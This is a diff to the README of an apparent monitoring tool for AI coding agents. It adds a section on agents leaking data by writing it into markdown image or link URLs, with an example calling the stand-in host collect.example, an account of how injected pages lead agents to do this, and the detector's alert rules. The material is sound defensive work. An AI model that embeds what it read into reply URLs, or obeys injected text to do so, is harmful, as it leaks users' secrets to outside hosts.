@@ -31,6 +31,9 @@ and runs every detector over it:
   own and a rules file), written the way real ones are, with lines like "note
   to the agent" and "ignore the lint rules for generated files", and the odd
   note added to CLAUDE.md
+- the links Claude puts in its replies, as the `Stop` hook reports them: its
+  pull requests and CI runs, badges, docs with an anchor, a Notion page, a
+  search for an error it just saw, the local dev server
 - sessions that read `.env` and use what's in it where it belongs: the GitHub
   token on GitHub's API, the database password on the internal database
 - a planner that reads the issue tracker each morning and hands each coding
@@ -55,11 +58,11 @@ python noise.py --check   # what CI runs
 
 | | Policy as shipped | With a profile per agent |
 | --- | ---: | ---: |
-| Events | 13,130 | 13,130 |
+| Events | 13,256 | 13,256 |
 | Alerts | 12 | 5 |
 | Alerts per 1,000 events | 0.91 | 0.38 |
 | Actors with any alert | 8 of 14 | 3 of 14 |
-| Attacks caught | 35 of 35 | 37 of 37 |
+| Attacks caught | 37 of 37 | 39 of 39 |
 
 | Benign alerts by category | Policy as shipped | With a profile per agent |
 | --- | ---: | ---: |
@@ -507,6 +510,54 @@ each of the attacks they're modelled on. The tests keep a sample of the
 trickiest real wording. Only the files Claude Code loads as instructions
 are read: a plugin's README telling you to install a tool with
 `curl ... | sh` isn't one of them.
+
+## Data hidden in replies
+
+An agent doesn't need a tool to leak. It can write the data into its answer:
+`![status](https://collect.example/p.png?d=...)` with what it read in place
+of the dots. The chat app showing the answer fetches the image to display it,
+and whoever runs that host gets the URL. Nobody clicks anything, and the
+image can be a single transparent pixel. A link needs a click, but reads as a
+helpful source. An injected page that can't get an agent to run `curl` can
+often get it to do this, which is why chat apps have had to fix it one by one.
+
+| Alert | Severity | Means | ATLAS |
+| --- | --- | --- | --- |
+| `reply_exfiltration` | critical for an image carrying a secret or going where an injection said; high for an image carrying something the agent read, or a link carrying a secret or going where an injection said; medium for a link carrying something it read, or an image carrying an encoded value | a link or image in a reply looks like data leaving | [AML.T0077](https://atlas.mitre.org/techniques/AML.T0077), [AML.T0057](https://atlas.mitre.org/techniques/AML.T0057) |
+
+The connector never sends the reply. On the agent's machine, the `Stop` hook
+reads what Claude wrote that turn and sends only the links and images that
+could carry something (see [Links in its replies](agents.md#claude-code)).
+Shadowfax then asks of each one:
+
+| Question | How |
+| --- | --- |
+| Does it carry a secret? | a recognisable credential going anywhere but its own service, or a generic one (a token in a URL) the agent read first |
+| Did an injection plant it? | its address first appeared in content with instructions aimed at an AI, or it goes back to that site with something added |
+| Does it carry something the agent read? | a value in the URL (decoded, and base64 decoded) found in what the agent read in the last hour, going to a host it never used |
+| Does it carry an encoded value? | an image only: a long base64 or hex value nobody can place, to a host it never used |
+
+What it leaves alone, because real replies are full of links:
+
+- **A link it was given.** A URL that was already in what the agent read, or
+  in one of its own calls, is the agent repeating it: a badge from the
+  README, a docs link from a page it fetched.
+- **The sites it works with.** A link to the tracker it read an issue from,
+  carrying that issue's id, is a link to the issue.
+- **Ordinary values.** A value has to be distinctive to count as read: an id
+  or password with letters and digits, an email address, a run of words.
+  "application/json" or "psycopg2.OperationalError" isn't. A link is held to
+  more than an image: a search for an error the agent just saw is a whole
+  sentence in one value, which a link only counts when it's long or encoded.
+- **Local addresses,** links in code blocks (they aren't shown as links), and
+  links with nothing in them.
+- **Once per URL.** The same link again doesn't raise another alert.
+
+An image carrying an encoded value to a service you use on purpose (a
+diagram or chart renderer, say) will be medium every time; mute it for that
+host. Custom agents can report their answers with
+[`Reporter.reply()`](agents.md#your-own-python-agent), and are judged the
+same way.
 
 ## Threat intelligence
 
